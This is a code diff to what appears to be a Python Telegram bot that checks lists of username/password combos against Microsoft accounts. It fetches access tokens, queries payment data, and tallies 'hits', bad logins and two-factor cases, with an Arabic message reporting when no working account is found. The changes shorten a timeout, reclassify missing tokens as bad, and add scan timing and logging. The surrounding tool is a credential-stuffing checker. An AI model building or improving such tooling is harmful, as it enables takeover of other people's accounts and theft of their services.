@@ -28,7 +28,7 @@ try:
 except ValueError:
     THREADS = 10
 
-TIMEOUT = 10
+TIMEOUT = 7
 
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
 TEMP_DIR = os.path.join(BASE_DIR, "bot_files")
@@ -331,8 +331,7 @@ def check_single_account(username: str, password: str, cancel_event: threading.E
                 atk = None
 
         if not atk:
-            log_msg("AUTH_TOKEN", username, "Missing access_token")
-            return ("ERROR", None)
+            return ("BAD", None)
 
         pay_headers = {
             "Authorization": f'MSADELEGATE1.0="{atk}"',
@@ -407,6 +406,7 @@ def send_summary_safe(chat_id: int, text: str) -> None:
     for attempt in range(2):
         try:
             bot.send_message(chat_id, text)
+            log_msg("SUMMARY_SENT", str(chat_id), f"attempt={attempt + 1}")
             return
         except Exception as e:
             log_msg("SUMMARY_HTML_EXC", str(chat_id), f"attempt={attempt + 1} err={e}")
@@ -414,12 +414,16 @@ def send_summary_safe(chat_id: int, text: str) -> None:
     try:
         plain = re.sub(r"<[^>]+>", "", text)
         bot.send_message(chat_id, plain, parse_mode=None)
+        log_msg("SUMMARY_SENT", str(chat_id), "plain_fallback")
     except Exception as e2:
         log_msg("SUMMARY_PLAIN_EXC", str(chat_id), str(e2))
 
 
 def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Event, reply_to_msg_id=None):
+    start_ts = time.time()
     total = len(combos)
+    log_msg("SCAN_START", f"{chat_id}#{scan_id}", f"total={total}")
+
     lock = threading.Lock()
     stats = {"hits": 0, "bad": 0, "two_fa": 0, "errors": 0, "checked": 0}
     gamepass_lines = []
@@ -558,9 +562,12 @@ def run_scan_job(chat_id: int, scan_id: int, combos, cancel_event: threading.Eve
             if current and current.get("scan_id") == scan_id:
                 ACTIVE_SCANS.pop(chat_id, None)
 
+    elapsed = round(time.time() - start_ts, 2)
     if SHUTDOWN_EVENT.is_set() or cancel_event.is_set() or not is_current_scan(chat_id, scan_id, cancel_event):
-        log_msg("SCAN_CANCELLED", f"{chat_id}#{scan_id}", f"Stopped at {stats['checked']}/{total}")
+        log_msg("SCAN_CANCELLED", f"{chat_id}#{scan_id}", f"Stopped at {stats['checked']}/{total} in {elapsed}s")
         return
+
+    log_msg("SCAN_DONE", f"{chat_id}#{scan_id}", f"checked={stats['checked']}/{total} hits={stats['hits']} elapsed={elapsed}s")
 
     no_hits_line = "\n🚫 تم فحص الملف، لا يوجد صيد" if stats["hits"] == 0 else ""
 
